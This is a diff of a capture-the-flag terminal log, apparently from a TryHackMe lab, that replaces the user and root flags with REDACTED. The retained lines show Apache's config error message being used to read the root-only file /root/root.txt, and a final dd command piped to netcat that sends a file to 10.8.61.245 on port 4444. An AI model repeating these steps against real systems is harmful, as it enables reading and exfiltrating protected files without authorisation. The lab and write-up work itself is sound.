@@ -2,7 +2,7 @@ Script started on 2025-03-15 16:07:36+03:00 [COMMAND="ssh -i robots.dolivaw doli
 [?2004h]0;dolivaw@ubuntu-jammy: ~[01;32mdolivaw@ubuntu-jammy[00m:[01;34m~[00m$ ls
 [?2004luser.txt
 [?2004h]0;dolivaw@ubuntu-jammy: ~[01;32mdolivaw@ubuntu-jammy[00m:[01;34m~[00m$ cat user.txt
-[?2004lTHM{9b17d3c3e86c944c868c57b5a7fa07d8}[?2004h]0;dolivaw@ubuntu-jammy: ~[01;32mdolivaw@ubuntu-jammy[00m:[01;34m~[00m$ ls
+[?2004lTHM{REDACTED}[?2004h]0;dolivaw@ubuntu-jammy: ~[01;32mdolivaw@ubuntu-jammy[00m:[01;34m~[00m$ ls
 [?2004luser.txt
 [?2004h]0;dolivaw@ubuntu-jammy: ~[01;32mdolivaw@ubuntu-jammy[00m:[01;34m~[00m$ sudo -l
 [?2004lMatching Defaults entries for dolivaw on ubuntu-jammy:
@@ -263,7 +263,7 @@ IncludeOptional sites-enabled/*.conf
 [Sat Mar 15 13:25:42.929678 2025] [core:warn] [pid 2138:tid 139697969178496] AH00111: Config variable ${APACHE_LOG_DIR} is not defined
 [Sat Mar 15 13:25:42.929704 2025] [core:warn] [pid 2138:tid 139697969178496] AH00111: Config variable ${APACHE_LOG_DIR} is not defined
 AH00526: Syntax error on line 1 of /root/root.txt:
-Invalid command 'THM{2a279561f5eea907f7617df3982cee24}', perhaps misspelled or defined by a module not included in the server configuration
+Invalid command 'THM{REDACTED}', perhaps misspelled or defined by a module not included in the server configuration
 [?2004h]0;dolivaw@ubuntu-jammy: ~[01;32mdolivaw@ubuntu-jammy[00m:[01;34m~[00m$ [K^C[?2004l[?2004h[?2004l
 [?2004h]0;dolivaw@ubuntu-jammy: ~[01;32mdolivaw@ubuntu-jammy[00m:[01;34m~[00m$ dd if ap   =apache.conf status=progrss |    ess | c nc 10.8.61.245 4444
 [?2004l14+1 records in
